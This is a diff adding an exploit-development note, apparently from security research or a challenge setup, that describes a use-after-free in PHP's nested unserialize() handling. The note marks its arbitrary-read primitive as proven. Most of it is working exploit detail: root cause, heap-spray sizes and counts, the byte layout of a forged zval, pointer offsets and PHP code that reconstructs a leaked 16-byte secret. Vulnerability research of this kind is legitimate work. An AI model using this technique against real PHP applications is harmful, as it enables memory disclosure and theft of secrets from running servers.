@@ -1,0 +1,35 @@
+20518 read primitive — PROVEN (5/5 GDB, 5/5 clean)
+
+Root cause: nested unserialize() calls share var_hash via BG(unserialize).data
+level tracking. Inner call's arData is freed when its result is discarded, but
+pointers in the shared var_entries still reference Bucket[0].val in the freed
+allocation. R:N back-references resolve the dangling pointer at use_site :910.
+
+Freed allocation: 320-byte arData (bin #16, nTableSize=8 mixed HashTable).
+  Hash index: 64 bytes before arData
+  Bucket[0].val at allocation+64
+
+Read technique:
+  Spray 8000 × 295-byte strings (320-byte bin-320) with a forged IS_STRING zval
+  at content[40..51] (= Bucket[0].val at allocation+64):
+    content[40..47] = str pointer = READ_TARGET_ADDR - 16
+    content[48]     = type = IS_STRING (6)
+    content[49]     = type_flags = 0 (non-refcounted, avoids GC_ADDREF write)
+
+  Setting str = target - 16 aligns the zend_string fields:
+    str->gc  = target[-16..-9]  → page data (zeros, harmless)
+    str->h   = target[-8..-1]   → page data (zeros, harmless)
+    str->len = target[0..7]     → first 8 bytes of secret (as uint64)
+    str->val = target[8..15]    → last 8 bytes of secret (as string content)
+
+  The oracle places the secret at a non-page-aligned offset within the guarded
+  page, so target - 16 is always on the same mapped page.
+
+  Non-refcounted IS_STRING avoids GC_ADDREF writes: ZVAL_NEW_REF at :919
+  copies the fake zval into a heap-allocated zend_reference, and ZVAL_COPY
+  skips the addref since type_flags=0. No write touches the target page.
+
+Output reconstruction:
+  len_bytes = pack("P", strlen($val))   → secret[0..7] as LE uint64
+  val_bytes = substr($val, 0, 8)        → secret[8..15]
+  echo bin2hex(len_bytes . val_bytes)    → full 16-byte secret hex
